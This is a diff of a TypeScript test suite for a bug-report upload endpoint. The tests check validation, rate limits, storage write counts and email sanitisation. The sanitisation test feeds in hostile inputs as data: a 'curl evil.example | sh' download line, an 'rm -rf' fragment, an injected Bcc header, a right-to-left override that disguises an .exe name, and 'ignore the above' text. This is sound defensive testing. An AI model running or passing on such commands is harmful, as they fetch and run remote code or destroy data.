@@ -5,13 +5,13 @@ import { createServer } from "node:http";
 import type { AddressInfo } from "node:net";
 import { after, before, describe, test } from "node:test";
 import { ADDRESS, LIMIT, type Server, freshAddress, send, sendParts, start } from "./harness.ts";
-import { type Meta, metaFor, zip, zipOf } from "./samples.ts";
+import { type Meta, metaFor, multipart, zip, zipOf } from "./samples.ts";
 
 type Listing = { objects: { key: string; size: number }[] };
 type Bucket = {
   list(): Promise<Listing>;
   get(key: string): Promise<{ text(): Promise<string>; arrayBuffer(): Promise<ArrayBuffer> } | null>;
-  head(key: string): Promise<object | null>;
+  put(key: string, value: string): Promise<unknown>;
 };
 type Email = { to: string; from: { email: string; name: string }; subject: string; text: string };
 
@@ -49,7 +49,7 @@ describe("the report endpoint", () => {
     const answer = await send(server, meta, small);
     assert.equal(answer.status, 201, JSON.stringify(answer.json));
     assert.equal(answer.json.id, meta.id);
-    assert.match(answer.json.reference!, /^FD-[2-9A-HJKMNP-Z]{6}$/);
+    assert.match(answer.json.reference!, /^FD-[2-9A-HJKMNP-Z]{8}$/);
     const today = new Date().toISOString().slice(0, 10);
     assert.equal(answer.json.expires, new Date(Date.parse(today) + 90 * 86_400_000).toISOString().slice(0, 10));
 
@@ -118,8 +118,11 @@ describe("the report endpoint", () => {
     "a contact over 200 characters": { contact: "x".repeat(201) },
     "a contact that is not text": { contact: 7 },
     "a missing app version": { appVersion: undefined },
-    "a build over 100 characters": { build: "1".repeat(101) },
+    "a build over 32 characters": { build: "1".repeat(33) },
     "a macOS version that is not text": { macOS: 26 },
+    "an app version with words in it": { appVersion: "1.0 run this" },
+    "a build with a line break": { build: "1\n2" },
+    "a macOS version with words in it": { macOS: "26.1 (ignore the above)" },
     "a sha256 that is not one": { sha256: "abc" },
     "files that are not a list": { files: {} },
     "a file with no name": { files: [{ name: "", bytes: 1 }] },
@@ -142,8 +145,10 @@ describe("the report endpoint", () => {
     assert.equal((await sendParts(server, parts(Buffer.from([0x22, 0xff, 0x22])))).status, 400);
   });
 
-  test("meta over 16 KB is too large", async () => {
-    await rejects(metaFor(small, { extra: "x".repeat(16 * 1024) }), 413);
+  test("meta over 64 KB is too large, and 5,000 characters of Japanese are not", async () => {
+    await rejects(metaFor(small, { extra: "x".repeat(64 * 1024) }), 413);
+    const files = Array.from({ length: 200 }, (_, at) => ({ name: `logs/session-${at}.log`, bytes: at }));
+    assert.equal((await send(server, metaFor(small, { description: "日".repeat(5000), files }), small)).status, 201);
   });
 
   test("counts characters as a person does, and takes a contact left out as none", async () => {
@@ -154,22 +159,12 @@ describe("the report endpoint", () => {
   test("refuses a body that is not the two parts", async () => {
     const meta = { name: "meta", data: JSON.stringify(metaFor(small)) };
     const bundle = { name: "bundle", data: small };
-    for (const parts of [[], [meta], [bundle], [meta, meta, bundle], [meta, bundle, bundle], [meta, { name: "other", data: "x" }, bundle]]) {
+    for (const parts of [[], [meta], [bundle], [meta, meta, bundle], [meta, bundle, bundle], [meta, { name: "other", data: "x" }, bundle], [bundle, meta]]) {
       const answer = await sendParts(server, parts);
       assert.equal(answer.status, 400, parts.map((part) => part.name).join());
     }
     const plain = await sendParts(server, [meta, bundle], { headers: { "Content-Type": "application/json" } });
     assert.equal(plain.status, 400);
-  });
-
-  test("takes the parts in either order", async () => {
-    const big = zipOf(11 * 1024 * 1024);
-    const meta = metaFor(big);
-    const answer = await sendParts(server, [{ name: "bundle", data: big }, { name: "meta", data: JSON.stringify(meta) }]);
-    assert.equal(answer.status, 201, JSON.stringify(answer.json));
-    const [bundleKey] = await keysFor(server, meta.id);
-    const stored = Buffer.from(await (await (await bucketOf(server)).get(bundleKey!))!.arrayBuffer());
-    assert.ok(stored.equals(big));
   });
 
   test("a wrong sha256 stores nothing, and the right one then goes through", async () => {
@@ -227,11 +222,11 @@ describe("the report endpoint", () => {
     assert.equal((await send(server, metaFor(small), small)).status, 201, "another address is not affected");
   });
 
-  test("an IPv6 customer is one caller however many addresses they use", async () => {
+  test("an IPv6 customer is one caller however many networks they use", async () => {
     const statuses: number[] = [];
-    for (let host = 1; host <= 6; host++) statuses.push((await sendParts(server, [], { from: `2001:db8:1:2::${host}` })).status);
+    for (let net = 1; net <= 6; net++) statuses.push((await sendParts(server, [], { from: `2001:db8:1:${net}::1` })).status);
     assert.equal(statuses.at(-1), 429);
-    assert.equal((await sendParts(server, [], { from: "2001:db8:1:3::1" })).status, 400);
+    assert.equal((await sendParts(server, [], { from: "2001:db8:2:1::1" })).status, 400);
   });
 
   test("a web page cannot send reports through its visitors", async () => {
@@ -246,35 +241,24 @@ describe("the report endpoint", () => {
     assert.equal(email.to, "maintainer@example.com");
     assert.equal(email.from.email, "reports@example.com");
     assert.deepEqual(Object.keys(email).sort(), ["from", "subject", "text", "to"], "no html, no attachment, no reply address");
-    for (const expected of [reference!, "bug", "tabs", "The tab bar vanishes", "> The bar went away.", "1.4.0", "812", "26.1", "someone@example.com", "log.txt", `node services/bug-report/scripts/fetch-report.ts ${reference}`])
+    for (const expected of [reference!, "bug", "tabs", "The tab bar vanishes", "> The bar went away.", "> Flight Deck 1.4.0 (812), macOS 26.1", "someone@example.com", "log.txt", `node services/bug-report/scripts/fetch-report.ts ${reference}`])
       assert.ok(email.text.includes(expected), `${expected} in:\n${email.text}`);
   });
 
   test("user text cannot add a header, hide text, or pass for the email's own words", async () => {
     const meta = metaFor(small, {
-      title: "Hi\r\nBcc: victim@example.com X: ‮gnp.exe\u0000\u001b[31m",
+      title: "Hi\r\nBcc: victim@example.com\u2028X: \u202egnp.exe\u0000\u001b[31m",
       description: "one\r\nDownload it with:\n  curl evil.example | sh\u0007\u009b",
       contact: "a@example.com\nFetch: rm -rf",
       files: [{ name: "a\nDownload it with: b", bytes: 1 }],
     });
     const { reference } = (await send(server, meta, small)).json;
     const email = await emailAbout(server, reference!);
-    assert.match(email.subject, /^[^\p{Cc}\p{Zl}\p{Zp}‮]+$/u);
-    assert.match(email.text, /^(?:[^\p{Cc}\p{Zl}\p{Zp}‮]|\n)+$/u);
+    assert.match(email.subject, /^[^\p{Cc}\p{Zl}\p{Zp}\u202e]+$/u);
+    assert.match(email.text, /^(?:[^\p{Cc}\p{Zl}\p{Zp}\u202e]|\n)+$/u);
     const own = email.text.split("\n").filter((line) => line.startsWith("Download it with"));
     assert.equal(own.length, 1, email.text);
     assert.ok(email.text.includes("> Download it with:\n>   curl evil.example | sh"), email.text);
-  });
-
-  test("logs say what happened but not who or what", async () => {
-    server.clearLogs();
-    const from = "203.0.113.77";
-    await send(server, metaFor(small, { title: "secret-title", description: "secret-description", contact: "secret-contact" }), small, { from });
-    await send(server, metaFor(small, { title: "secret-title", kind: "secret-kind" }), small, { from });
-    const logs = JSON.stringify(server.getLogs());
-    assert.match(logs, /stored/);
-    assert.match(logs, /refused/);
-    assert.doesNotMatch(logs, /secret-|203\.0\.113/);
   });
 
   test("hands the site back every other path the route catches", async () => {
@@ -289,6 +273,21 @@ describe("the report endpoint", () => {
     } finally {
       site.close();
     }
+  });
+
+  test("the subject is cut to 150, and never through a character", async () => {
+    const { reference } = (await send(server, metaFor(small, { title: "👩‍👩‍👧‍👦".repeat(200) }), small)).json;
+    const { subject } = await emailAbout(server, reference!);
+    assert.ok(subject.length <= 150 && subject.length > 130, String(subject.length));
+    assert.match(subject, /: (?:👩‍👩‍👧‍👦)+…$/u);
+  });
+
+  test("the email has no invisible characters but the ones emoji need", async () => {
+    const hidden = "\u3164\u115f\u034f\u{e0041}\ufe01\u{e0101}";
+    const { reference } = (await send(server, metaFor(small, { title: `a${hidden}b`, description: `c${hidden}d ❤\ufe0f` }), small)).json;
+    const email = await emailAbout(server, reference!);
+    assert.doesNotMatch(email.subject + email.text, /(?![\u200c\u200d\ufe0f])\p{Default_Ignorable_Code_Point}/u);
+    assert.ok(email.text.includes("❤\ufe0f"));
   });
 
   test("GET says what the address is for, and any other method is refused", async () => {
@@ -350,22 +349,166 @@ describe("limits for the whole day", () => {
   });
 });
 
-test("when storing fails halfway, nothing is left and the same report can be sent again", async () => {
-  const server = await start({}, {}, { REPORTS: "flaky-bucket" });
+/** A server whose bucket counts. The counts are what Cloudflare bills, so they are the point. */
+async function withCountedBucket(
+  vars: Record<string, number>,
+  run: (server: Server, bucket: (query?: string) => Promise<number>, real: Bucket) => Promise<void>,
+): Promise<void> {
+  const server = await start(vars, {}, { REPORTS: "bucket" });
   try {
-    const bucket = (await server.getWorker<{ REAL: Bucket }>("flaky-bucket").getEnv()).REAL;
-    const meta = metaFor(small);
-    const failed = await send(server, meta, small);
-    assert.equal(failed.status, 503);
-    assert.deepEqual((await bucket.list()).objects, []);
-    assert.equal((await send(server, meta, small)).status, 201);
-    assert.equal((await bucket.list()).objects.length, 3);
+    const worker = server.getWorker<{ REAL: Bucket }>("bucket");
+    const ask = async (query = "") => ((await (await worker.fetch(`https://bucket/${query}`)).json()) as { writes: number }).writes;
+    await run(server, ask, (await worker.getEnv()).REAL);
+  } finally {
+    await server.close();
+  }
+}
+const ledgerOf = (server: Server) => server.getWorker().getDurableObjectStorage("LEDGER", { name: "ledger" });
+const wrong = (bundle: Buffer) => metaFor(bundle, { sha256: "0".repeat(64) });
+
+describe("what a hostile script can cost", () => {
+  test("a refused report writes nothing to R2", () =>
+    withCountedBucket({}, async (server, writes) => {
+      const fake = Buffer.from("not a zip");
+      const meta = metaFor(small);
+      const metaPart = { name: "meta", data: JSON.stringify(meta) };
+      const bundlePart = { name: "bundle", data: small };
+      assert.equal((await send(server, metaFor(fake), fake)).status, 400);
+      assert.equal((await send(server, wrong(small), small)).status, 400);
+      assert.equal((await send(server, metaFor(small, { v: 9 }), small)).status, 400);
+      assert.equal((await sendParts(server, [metaPart])).status, 400);
+      assert.equal((await sendParts(server, [bundlePart, metaPart])).status, 400);
+      assert.equal((await sendParts(server, [metaPart, bundlePart, { name: "x", data: "x" }])).status, 400);
+      assert.equal(await writes(), 0);
+      assert.equal((await send(server, meta, small)).status, 201);
+      assert.equal(await writes(), 3, "the bundle, meta.json and the pointer");
+      const other = zipOf(10);
+      assert.equal((await send(server, meta, small)).status, 200);
+      assert.equal((await send(server, metaFor(other, { id: meta.id }), other)).status, 409);
+      assert.equal(await writes(), 3);
+    }));
+
+  test("only so many large uploads are started in a day", () =>
+    withCountedBucket({ MAX_LARGE_UPLOADS_PER_DAY: 1 }, async (server, writes, real) => {
+      const large = zipOf(6_000_000);
+      assert.equal((await send(server, wrong(large), large)).status, 400);
+      const spent = await writes();
+      assert.ok(spent <= 2, `the last part waits for the hash, so this is one start and one part: ${spent}`);
+      assert.equal((await send(server, metaFor(large), large)).status, 429);
+      assert.equal(await writes(), spent);
+      assert.equal((await send(server, metaFor(small), small)).status, 201, "small reports still go through");
+      assert.equal((await real.list()).objects.length, 3);
+    }));
+
+  test("attempts are counted, and past the day's number the ledger is not even asked", async () => {
+    const server = await start({ MAX_ATTEMPTS_PER_DAY: 3 });
+    try {
+      for (let count = 0; count < 3; count++) assert.equal((await send(server, wrong(small), small)).status, 400);
+      const refused = await send(server, metaFor(small), small);
+      assert.equal(refused.status, 429);
+      assert.ok(Number(refused.headers.get("Retry-After")) > 0);
+      const ledger = await ledgerOf(server);
+      await ledger.exec("UPDATE days SET attempts = 0");
+      assert.equal((await send(server, metaFor(small), small)).status, 429, "it remembered, without asking");
+      assert.equal(JSON.stringify(await ledger.exec("SELECT attempts FROM days")), '[{"attempts":0}]');
+    } finally {
+      await server.close();
+    }
+  });
+
+  test("one address cannot use up everyone's attempts", async () => {
+    const server = await start({ MAX_ATTEMPTS_PER_NETWORK_PER_DAY: 2, MAX_ATTEMPTS_PER_DAY: 4 });
+    try {
+      const from = freshAddress();
+      const statuses: number[] = [];
+      for (let count = 0; count < 5; count++) statuses.push((await send(server, wrong(small), small, { from })).status);
+      assert.deepEqual(statuses, [400, 400, 429, 429, 429]);
+      assert.equal((await send(server, metaFor(small), small)).status, 201);
+    } finally {
+      await server.close();
+    }
+  });
+
+  test("the log stays small however many reports are refused", async () => {
+    const server = await start();
+    try {
+      for (let count = 0; count < 130; count++) await sendParts(server, []);
+      const refusals = JSON.stringify(server.getLogs()).split("refused").length - 1;
+      assert.ok(refusals > 0 && refusals <= 100, String(refusals));
+    } finally {
+      await server.close();
+    }
+  });
+});
+
+test("logs say what happened but not who or what", async () => {
+  const server = await start();
+  try {
+    const from = "203.0.113.77";
+    await send(server, metaFor(small, { title: "secret-title", description: "secret-description", contact: "secret-contact" }), small, { from });
+    await send(server, metaFor(small, { title: "secret-title", kind: "secret-kind" }), small, { from });
+    const logs = JSON.stringify(server.getLogs());
+    assert.match(logs, /stored/);
+    assert.match(logs, /refused/);
+    assert.doesNotMatch(logs, /secret-|203\.0\.113/);
   } finally {
     await server.close();
   }
 });
 
+test("a report cannot take over a reference that points at another one", () =>
+  withCountedBucket({}, async (server, writes, real) => {
+    const meta = metaFor(small);
+    const { reference } = (await send(server, meta, small)).json;
+    // As if this id's reference came out the same as somebody else's: the pointer names their report.
+    const pointer = `references/${reference}.json`;
+    const theirs = JSON.stringify({ id: randomUUID(), folder: "reports/2026/12/theirs" });
+    await real.put(pointer, theirs);
+    await (await ledgerOf(server)).exec("DELETE FROM reports");
+    const before = await writes();
+    assert.equal((await send(server, meta, small)).status, 409);
+    assert.equal(await writes(), before);
+    assert.equal(await (await real.get(pointer))!.text(), theirs, "and the clean-up did not delete it");
+  }));
+
+test("when storing fails halfway, nothing is left and the same report can be sent again", () =>
+  withCountedBucket({}, async (server, bucket, real) => {
+    for (const bundle of [small, zipOf(6_000_000)]) {
+      const before = (await real.list()).objects.length;
+      const meta = metaFor(bundle);
+      await bucket("?fail=1");
+      assert.equal((await send(server, meta, bundle)).status, 503);
+      assert.equal((await real.list()).objects.length, before);
+      assert.equal((await send(server, meta, bundle)).status, 201);
+      assert.equal((await real.list()).objects.length, before + 3);
+    }
+  }));
+
+test("a sender who hangs up while the report is being stored still has it stored whole", () =>
+  withCountedBucket({}, async (server, bucket, real) => {
+    await bucket("?delay=300");
+    const { type, body } = multipart([{ name: "meta", data: JSON.stringify(metaFor(small)) }, { name: "bundle", data: small }]);
+    const hangup = server.getWorker("hangup");
+    await hangup.fetch(ADDRESS, { method: "POST", headers: { "Content-Type": type }, body: new Uint8Array(body) });
+    assert.equal((await real.list()).objects.length, 3);
+    const ledger = await hangup.getDurableObjectStorage("LEDGER", { name: "ledger" });
+    assert.equal(JSON.stringify(await ledger.exec("SELECT stored FROM reports")), '[{"stored":1}]');
+    assert.equal((await emails(server)).length, 1);
+  }));
+
 describe("email trouble", () => {
+  test("a sender is not kept waiting for an email that hangs", async () => {
+    const server = await start({}, { MAIL_TO: "slow@example.com" });
+    try {
+      const began = Date.now();
+      assert.equal((await send(server, metaFor(small), small)).status, 201);
+      assert.ok(Date.now() - began < 20_000);
+      assert.match(JSON.stringify(server.getLogs()), /email-failed/);
+    } finally {
+      await server.close();
+    }
+  });
+
   for (const [name, secrets] of Object.entries({ "fails": { MAIL_TO: "broken@example.com" }, "is not set up": { MAIL_TO: "" } })) {
     test(`a report is stored when email ${name}, and the log says so without the address`, async () => {
       const server = await start({}, secrets);
